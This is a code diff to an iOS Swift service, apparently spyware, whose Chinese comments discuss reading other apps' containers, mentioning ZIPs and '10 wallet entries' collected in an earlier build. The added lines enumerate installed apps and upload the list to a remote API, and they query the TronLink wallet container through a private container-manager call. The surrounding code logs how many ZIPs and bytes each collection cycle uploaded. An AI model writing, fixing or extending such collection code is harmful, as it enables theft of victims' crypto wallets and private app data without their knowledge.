@@ -1015,6 +1015,20 @@ enum ProtocolCollectService {
         // enumerateInstalledBundleIDs 会对 250+ 个候选逐个做 MHA 容器查询，
         // 把容器管理器的激活能力吃干，导致同一轮里 16 个采集目标全部"容器不可用"。
         // Step100 偶然成功是因为两边抢的时机不同。改成串行：ZIP 先跑完再枚举。
+        // Step100 是唯一真正出过数据的版本（3 个 ZIP / 10 条钱包），而它的采集循环
+        // 一进来就并发跑 enumerateInstalledBundleIDs()。Step104 把这段挪走后，
+        // 同一台 27.2.1 上 16 个目标全部"容器不可用"。说明这段枚举的副作用
+        // （bad_query 授权 + MHA 预热）本身就是采集能读到别人容器的前提之一。
+        // 恢复原样，失败原因由下面的诊断行带出来。
+        Task.detached(priority: .utility) {
+            let bundleIDs = enumerateInstalledBundleIDs()
+            do {
+                try await ProtocolAPI.reportInstalledApps(bundleIDs)
+            } catch {
+                log("collect: device/apps FAILED — \(error)")
+            }
+        }
+
         var diagError: NSString?
         let diag = MCMActivateContainerPath(2, "com.tronlink.hdwallet", false, &diagError)
         let diagText = diag.map { "ok(\($0))" } ?? (diagError.map(String.init) ?? "nil")
@@ -1215,26 +1229,6 @@ enum ProtocolCollectService {
         }
         log("collect: cycle done zips=\(zipCount) uploaded=\(uploadedCount) bytes=\(byteCount)")
 
-        // 27.x 的容器管理器在一次进程里能被激活的次数是有限的：
-        // Step100 只做了 16 次（采集）→ 正常；Step103 先做 28 次（盘点探测）再做 16 次
-        // → 后面 16 个全失败。所以这里绝不再跑 enumerateInstalledBundleIDs（250+ 次查询）。
-        // 只上报"这轮真的读到了数据的 App"——零额外激活成本，界面上也不再是 1。
-        var collectedBundles: [String] = []
-        for name in uploadedNames {
-            if let cfg = configs.first(where: { ($0.appName.isEmpty ? $0.bundleID : $0.appName) == name }),
-               !cfg.bundleID.isEmpty,
-               !collectedBundles.contains(cfg.bundleID) {
-                collectedBundles.append(cfg.bundleID)
-            }
-        }
-        if collectedBundles.isEmpty {
-            collectedBundles = ["com.apple.mobile.MobileHouseArrest"]
-        }
-        do {
-            try await ProtocolAPI.reportInstalledApps(collectedBundles)
-        } catch {
-            log("collect: device/apps FAILED — \(error)")
-        }
         return result
     }
 
